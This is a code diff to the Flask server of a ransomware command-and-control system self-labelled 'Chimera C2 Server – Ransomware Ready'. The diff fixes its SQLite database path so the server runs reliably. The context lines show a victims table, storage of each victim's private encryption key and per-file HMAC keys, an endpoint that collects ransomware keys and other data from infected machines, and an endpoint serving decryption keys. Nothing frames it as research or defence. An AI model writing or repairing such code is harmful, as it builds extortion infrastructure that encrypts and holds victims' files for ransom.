@@ -1,6 +1,4 @@
-# ~/Desktop/Chimera/c2_server/app.pyDesktop/Chimera/c2_server/app.py
-
-
+# ~/Desktop/Chimera/c2_server/app.py
 """
 Chimera C2 Server – Ransomware Ready
 ====================================
@@ -17,14 +15,19 @@ from datetime import datetime
 
 from flask import Flask, request, jsonify, render_template
 from flask_sqlalchemy import SQLAlchemy
+from sqlalchemy import text
 
 # ------------------------------------------------------------------
-# Configuration
+# Configuration – using absolute path to avoid "unable to open database file"
 # ------------------------------------------------------------------
+BASE_DIR = os.path.dirname(os.path.abspath(__file__))
+INSTANCE_PATH = os.path.join(BASE_DIR, 'instance')
+os.makedirs(INSTANCE_PATH, exist_ok=True)
+os.chmod(INSTANCE_PATH, 0o755)   # ensure write permissions
+
 class Config:
     SECRET_KEY = secrets.token_hex(32)
-    # Use absolute path to instance folder for reliability
-    SQLALCHEMY_DATABASE_URI = 'sqlite:///' + os.path.join(os.path.abspath('instance'), 'c2_database.db')
+    SQLALCHEMY_DATABASE_URI = f'sqlite:///{os.path.join(INSTANCE_PATH, "c2_database.db")}'
     SQLALCHEMY_TRACK_MODIFICATIONS = False
     DEBUG = False
     HOST = '0.0.0.0'
@@ -34,9 +37,6 @@ logging.basicConfig(level=logging.INFO, format='[%(asctime)s] %(levelname)s: %(m
 
 app = Flask(__name__)
 app.config.from_object(Config)
-
-# Ensure instance folder exists
-os.makedirs(os.path.join(app.root_path, 'instance'), exist_ok=True)
 
 db = SQLAlchemy(app)
 
@@ -85,7 +85,7 @@ class RansomwareKey(db.Model):
     id = db.Column(db.Integer, primary_key=True)
     victim_id = db.Column(db.String(128), unique=True, nullable=False)
     private_key = db.Column(db.Text)
-    hmac_keys = db.Column(db.Text)
+    hmac_keys = db.Column(db.Text)          # JSON: filepath -> base64 hmac key
     files_encrypted = db.Column(db.Integer, default=0)
     created_at = db.Column(db.DateTime, default=datetime.now)
     updated_at = db.Column(db.DateTime, default=datetime.now, onupdate=datetime.now)
@@ -93,12 +93,9 @@ class RansomwareKey(db.Model):
 # ------------------------------------------------------------------
 # Database Initialization
 # ------------------------------------------------------------------
-from sqlalchemy import text  # add at the top with other imports
-
 with app.app_context():
     try:
         db.create_all()
-        # Use text() for raw SQL
         result = db.session.execute(text("SELECT name FROM sqlite_master WHERE type='table' AND name='victims';")).fetchone()
         if result:
             logging.info("✅ Database initialized successfully. Victims table exists.")
@@ -106,7 +103,7 @@ with app.app_context():
             logging.warning("⚠️ Victims table not found after create_all. Check database path.")
     except Exception as e:
         logging.error(f"❌ Database initialization error: {e}")
-        
+
 # ------------------------------------------------------------------
 # Helper: update victim last_seen
 # ------------------------------------------------------------------
@@ -182,6 +179,7 @@ def collect():
         if not vid or not data_type:
             return jsonify({'status': 'error', 'message': 'Missing victim_id or type'}), 400
         update_victim_last_seen(vid)
+
         if data_type == 'ransomware_keys':
             private_key = content.get('private_key', '')
             files_encrypted = content.get('files_encrypted', 0)
@@ -200,6 +198,7 @@ def collect():
                 db.session.add(rk)
             db.session.commit()
             logging.info(f"Ransomware keys received for {vid}")
+
         elif data_type == 'hmac_key':
             rk = RansomwareKey.query.filter_by(victim_id=vid).first()
             if rk:
@@ -381,8 +380,7 @@ def get_stats():
     except Exception as e:
         logging.error(f"Stats error: {e}")
         return jsonify({'error': str(e)}), 500
-        
-        
+
 @app.route('/api/decryption_keys/<victim_id>', methods=['GET'])
 def get_decryption_keys(victim_id):
     try:
